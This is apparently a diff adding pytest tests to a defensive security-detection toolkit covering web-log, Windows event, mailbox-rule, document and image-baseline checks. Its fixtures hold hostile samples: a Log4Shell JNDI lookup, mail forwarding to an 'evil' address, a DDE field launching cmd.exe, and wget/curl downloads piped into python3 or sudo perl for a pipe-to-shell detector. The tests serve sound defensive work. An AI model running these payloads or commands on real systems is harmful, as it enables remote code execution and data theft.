@@ -4,6 +4,7 @@ import contextlib
 import csv
 import io
 import json
+import re
 import zlib
 from pathlib import Path
 
@@ -260,3 +261,78 @@ def test_damaged_csv_is_an_error_not_a_traceback(tmp_path):
     put(tmp_path / "report.csv", "user,mfa_active\na\rb,true\n")
     code, _, err = run("AWSExposureCheck", tmp_path)
     assert code == 1 and "could not process input" in err
+
+
+# --- found by a second round of synthetic data ---
+
+
+def test_log4shell_lookup_in_a_header(tmp_path):
+    log = put(
+        tmp_path / "a.log",
+        f'1.2.3.4 - - {STAMP} "GET / HTTP/1.1" 200 1 "-" "${{jndi:ldap://x/a}}"\n',
+    )
+    assert "log4shell" in categories("WebAttackDetector", log)
+
+
+def test_event_viewer_csv(tmp_path):
+    path = put(
+        tmp_path / "e.csv",
+        "Keywords,Date and Time,Source,Event ID,Task Category\n"
+        'Audit Success,03/11/2026 09:20:00,Auditing,4720,Accounts,"A user account was created.\n'
+        'New Account:\n\tAccount Name:\t\tsvc_new"\n',
+    )
+    records = run("WinEventHunter", path, "--dayfirst")[1]
+    assert records[0]["category"] == "account-created" and "svc_new" in records[0]["summary"]
+    assert records[0]["timestamp"].startswith("2026-11-03")
+
+
+@pytest.mark.parametrize("operation", ["Set-Mailbox", "Add-MailboxPermission"])
+def test_mailbox_findings_name_the_mailbox(tmp_path, operation):
+    settings = {"Identity": "cfo", "ForwardingSmtpAddress": "smtp:x@evil.net"}
+    if operation != "Set-Mailbox":
+        settings = {"Identity": "cfo", "User": "m@example.com", "AccessRights": "FullAccess"}
+    event = sample("M365MailboxRules").event(operation, **settings)
+    records = run("M365MailboxRules", put(tmp_path / "a.json", json.dumps([event])))[1]
+    assert records and "cfo" in records[0]["summary"]
+
+
+def test_dde_field_split_across_runs(tmp_path):
+    body = (
+        '<w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main">'
+        "<w:r><w:instrText>DDE</w:instrText></w:r>"
+        '<w:r><w:instrText xml:space="preserve">AUTO cmd.exe "/k x"</w:instrText></w:r>'
+        "</w:document>"
+    )
+    sample("DocCheck").docx(tmp_path / "a.docx", {"word/header1.xml": body})
+    assert "dde" in categories("DocCheck", tmp_path / "a.docx")
+
+
+@pytest.mark.parametrize("mark", ["(@)", "{@}", "(at)"])
+def test_more_ways_of_defanging_an_address(mark):
+    refang = tool("IOCExtract").indicators.refang
+    assert refang(f"bad{mark}evil[.]com") == "bad@evil.com"
+
+
+@pytest.mark.parametrize(
+    "command,hostile",
+    [
+        ("wget -qO- http://x | python3", True),
+        ("curl -s http://x | sudo perl", True),
+        ("curl -s http://x | python3 -m json.tool", False),
+        ("curl -s http://x | python -c 'import sys'", False),
+    ],
+)
+def test_download_piped_to_an_interpreter(command, hostile):
+    from secscripts.indicators import PIPE_TO_SHELL
+
+    assert bool(re.search(PIPE_TO_SHELL, command)) is hostile
+
+
+def test_first_enabled_service_on_an_image_is_reported(tmp_path):
+    image = tmp_path / "image"
+    put(image / "etc" / "passwd", "root:x:0:0:root:/root:/bin/sh\n")
+    (image / "etc" / "systemd" / "system").mkdir(parents=True)
+    base = tmp_path / "base.json"
+    assert run("BaselineDiff", "snapshot", "--root", image, "-o", base)[0] == 0
+    put(image / "etc" / "systemd" / "system" / "multi-user.target.wants" / "new.service", "[x]\n")
+    assert "service-added" in categories("BaselineDiff", "diff", base, "--root", image)
